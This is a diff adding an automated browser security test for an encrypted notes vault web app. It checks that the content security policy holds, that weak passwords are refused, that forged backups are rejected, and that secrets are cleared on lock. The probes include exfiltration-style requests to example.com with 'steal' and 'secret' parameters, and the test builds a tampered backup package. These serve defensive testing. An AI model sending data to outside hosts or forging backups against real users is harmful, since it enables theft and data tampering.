@@ -1,0 +1,90 @@
+// Checks for the fixes that came out of the security review.
+const { chromium } = require('/opt/npm-tools/node_modules/playwright');
+const assert = require('assert');
+const fs = require('fs'), path = require('path'), http = require('http');
+
+(async () => {
+  const step = s => console.log('ok  ', s);
+  const html = fs.readFileSync(path.join(__dirname, 'index.html'));
+  const server = http.createServer((q, r) => { r.writeHead(200, { 'content-type': 'text/html' }); r.end(html); }).listen(0);
+  const browser = await chromium.launch({ executablePath: '/usr/bin/google-chrome', args: ['--no-sandbox'] });
+  const page = await (await browser.newContext({ viewport: { width: 420, height: 900 }, acceptDownloads: true })).newPage(); const errors = [];
+  page.on('pageerror', e => errors.push(String(e)));
+  const toast = t => page.waitForFunction(x => document.querySelector('#toast').textContent.includes(x), t, { timeout: 60000 });
+  await page.goto('http://localhost:' + server.address().port + '/'); await page.waitForSelector('#new-vault');
+
+  // ---- the page only runs its own scripts and only talks to Dropbox ----
+  const csp = await page.getAttribute('meta[http-equiv="Content-Security-Policy"]', 'content');
+  assert(csp.includes("default-src 'none'") && !csp.includes("'unsafe-inline' 'wasm") && !/script-src[^;]*unsafe-inline/.test(csp) && !/script-src[^;]*unsafe-eval'/.test(csp.replace(/wasm-unsafe-eval/g, '')));
+  const probe = await page.evaluate(async () => {
+    const out = {};
+    const s = document.createElement('script'); s.textContent = 'window.__injected = 1'; document.head.append(s); out.injected = window.__injected;
+    // run from the page's own timer: the test harness itself is exempt from the eval rule
+    out.evalBlocked = await new Promise(r => setTimeout(() => { try { (0, eval)('1 + 1'); r(false); } catch (e) { r(true); } }, 0));
+    try { await fetch('https://example.com/steal?x=1', { mode: 'no-cors' }); out.fetched = true; } catch (e) { out.fetchBlocked = true; }
+    const img = new Image(); out.imgBlocked = await new Promise(r => { img.onerror = () => r(true); img.onload = () => r(false); img.src = 'https://example.com/pixel.png?secret=1'; setTimeout(() => r('timeout'), 4000); });
+    return out;
+  });
+  assert.strictEqual(probe.injected, undefined, 'an injected script does not run'); assert(probe.evalBlocked, 'eval is blocked'); assert(probe.fetchBlocked, 'requests to other sites are blocked'); assert.strictEqual(probe.imgBlocked, true, 'images from other sites are blocked');
+  step('content security policy: injected scripts, eval, and requests or images to other sites are all blocked');
+
+  // ---- the strength meter no longer flatters predictable passwords ----
+  const rate = p => page.evaluate(x => strength(x), p);
+  for (const weak of ['Summer2026!!', 'Liverpool1989!', 'Jennifer123456', 'aaaaaaaaaaaaaaaa', 'abcdefghijklmnop', 'Monday Monday Monday', 'Dragon!!!!!!!!'])
+    assert.strictEqual((await rate(weak)).ok, false, weak + ' should be refused');
+  for (const weak of ['Summer2026!!', 'Tr0ub4dor&3xyz', 'September-2026-Holiday']) assert((await rate(weak)).bits < 65, weak + ' must not qualify for a zip');
+  for (const good of ['lamp river cactus violin orbit mango', 'kT9#mQ2$vX7!pL4&wZ', 'qhzjkuwyebxnmtrpoias', 'correct horse battery staple']) assert.strictEqual((await rate(good)).ok, true, good + ' should be accepted');
+  assert((await rate('lamp river cactus violin orbit mango')).bits >= 65); assert((await rate('kT9#mQ2$vX7!pL4&wZ')).bits >= 65);
+  step('passphrases built from a word, a year and a symbol are refused; random words and random characters pass');
+
+  // ---- a doctored backup package cannot overwrite or delete notes ----
+  await page.click('#new-vault'); await page.fill('#cv-name', 'Audit'); await page.click('#cv-suggest'); const pass = await page.textContent('#cv-suggested');
+  await page.click('#cv-go'); await page.waitForSelector('#rc-sk', { timeout: 90000 }); await page.check('#rc-chk'); await page.click('#rc-go'); await page.waitForSelector('#new-note');
+  for (const [t, b] of [['Keep me', 'the genuine text'], ['Delete target', 'still here']]) {
+    await page.click('#new-note'); await page.fill('#ed-title', t); await page.fill('#ed-body', b);
+    await page.waitForFunction(() => document.querySelector('#ed-status').textContent === 'Saved and encrypted', null, { timeout: 15000 });
+  }
+  const pkg = JSON.parse(await page.evaluate(async () => VN.makePackage([VN.packVault(S.vault, await Store.allItems(S.vault.id))])));
+  const ids = await page.evaluate(() => [...S.notes.values()].map(n => ({ id: n.id, title: n.title })));
+  const keepId = ids.find(n => n.title === 'Keep me').id, delId = ids.find(n => n.title === 'Delete target').id;
+  const forged = JSON.parse(JSON.stringify(pkg)), far = Date.now() + 1e10;
+  for (const it of forged.vaults[0].items) {
+    if (it.id === keepId) { it.mt = far; const raw = Buffer.from(it.ct, 'base64'); raw[5] ^= 1; it.ct = raw.toString('base64'); }          // a "newer" copy with altered contents
+    if (it.id === delId) { it.type = 'tomb'; it.was = 'note'; it.mt = far; delete it.wk; delete it.iv; delete it.ct; }                       // a "newer" deletion
+  }
+  forged.vaults[0].items.push({ id: 'extra-unstamped', type: 'note', ref: '', wk: forged.vaults[0].items.find(i => i.id === keepId).wk, iv: forged.vaults[0].items.find(i => i.id === keepId).iv, ct: forged.vaults[0].items.find(i => i.id === keepId).ct });
+  const unlock = async () => { await page.click('[data-open]'); await page.fill('#ul-pass', pass); await page.click('#ul-go'); await page.waitForSelector('#new-note', { timeout: 90000 }); };
+  await page.click('#lock'); await page.waitForSelector('[data-open]');
+  await page.setInputFiles('#import-file', { name: 'forged.json', mimeType: 'application/json', buffer: Buffer.from(JSON.stringify(forged)) });
+  await page.click('.modal .btn.primary'); await toast('held ready');
+  assert.strictEqual(await page.evaluate(async id => (await Store.get(id)).type, delId), 'note', 'nothing is touched while the vault is locked');
+  await unlock(); await toast('failed the vault\'s integrity check');
+  const after = await page.evaluate(() => [...S.notes.values()].map(n => n.title + '=' + n.body).sort());
+  assert.deepStrictEqual(after, ['Delete target=still here', 'Keep me=the genuine text']);
+  assert.strictEqual(await page.evaluate(async () => (await Store.allItems('pending:' + S.vault.id)).length), 0, 'the held copy is cleared'); assert.strictEqual(await page.evaluate(() => !!S.vault.pendingImport), false);
+  // a genuine package still merges: an edit made after the export survives, and a note deleted after it comes from the package only if newer
+  await page.click('text=Keep me'); await page.fill('#ed-body', 'edited after the export'); await page.waitForFunction(() => document.querySelector('#ed-status').textContent === 'Saved and encrypted', null, { timeout: 15000 });
+  const later = JSON.parse(await page.evaluate(async () => VN.makePackage([VN.packVault(S.vault, await Store.allItems(S.vault.id))])));
+  await page.fill('#ed-body', 'rolled back by mistake'); await page.waitForFunction(() => document.querySelector('#ed-status').textContent === 'Saved and encrypted', null, { timeout: 15000 });
+  await page.click('#lock'); await page.waitForSelector('[data-open]');
+  await page.setInputFiles('#import-file', { name: 'old.json', mimeType: 'application/json', buffer: Buffer.from(JSON.stringify(pkg)) }); await page.click('.modal .btn.primary'); await toast('held ready');
+  await unlock(); await toast('Imported package');
+  assert.strictEqual(await page.evaluate(id => S.notes.get(id).body, keepId), 'rolled back by mistake', 'an older genuine package does not replace newer notes');
+  step('a doctored package is held until unlock, then every forged entry is refused; an older genuine package changes nothing newer');
+
+  // ---- nothing taken out of the vault stays on the Tools screen after locking ----
+  await page.click('#settings'); await page.click('#set-split'); await page.fill('#ask-pass', pass); await page.click('.modal button[type=submit]'); await page.waitForSelector('#ks-secret');
+  assert((await page.inputValue('#ks-secret')).includes('Secret Key: V1-'));
+  await page.click('#tool-back'); await page.click('#open-keys'); await page.fill('#pk-name', 'Me'); await page.click('#pk-create'); await page.waitForSelector('#pk-card');
+  await page.fill('#pk-text', 'private words'); await page.click('#pk-enc'); await page.waitForSelector('#pk-out'); const sealed = await page.inputValue('#pk-out');
+  await page.click('#pk-clear'); await page.fill('#pk-text', sealed); await page.click('#pk-dec'); await page.waitForFunction(() => (document.querySelector('#pk-out') || {}).value === 'private words');
+  await page.click('#tab-notes'); await page.click('#lock'); await page.waitForSelector('[data-open]'); await page.click('#tab-tools');
+  assert.strictEqual(await page.locator('#pk-out').count(), 0); assert(!(await page.textContent('body')).includes('private words'));
+  if (await page.locator('#tool-back').count()) await page.click('#tool-back'); await page.click('#open-split'); assert.strictEqual(await page.inputValue('#ks-secret'), '');
+  assert.strictEqual(await page.evaluate(() => JSON.stringify([T.ks.secret, T.ks.pieces, T.pk.out, T.pk.text])), '["",null,null,""]');
+  step('after locking, the Secret Key in the splitter and a decrypted message are gone from the Tools tab');
+
+  assert.deepStrictEqual(errors, [], 'page errors: ' + errors.join(' | '));
+  await browser.close(); server.close();
+  console.log('ALL SECURITY CHECKS PASSED');
+})().catch(e => { console.error('SECURITY TEST FAIL:', String(e && e.stack || e).slice(0, 900)); process.exit(1); });
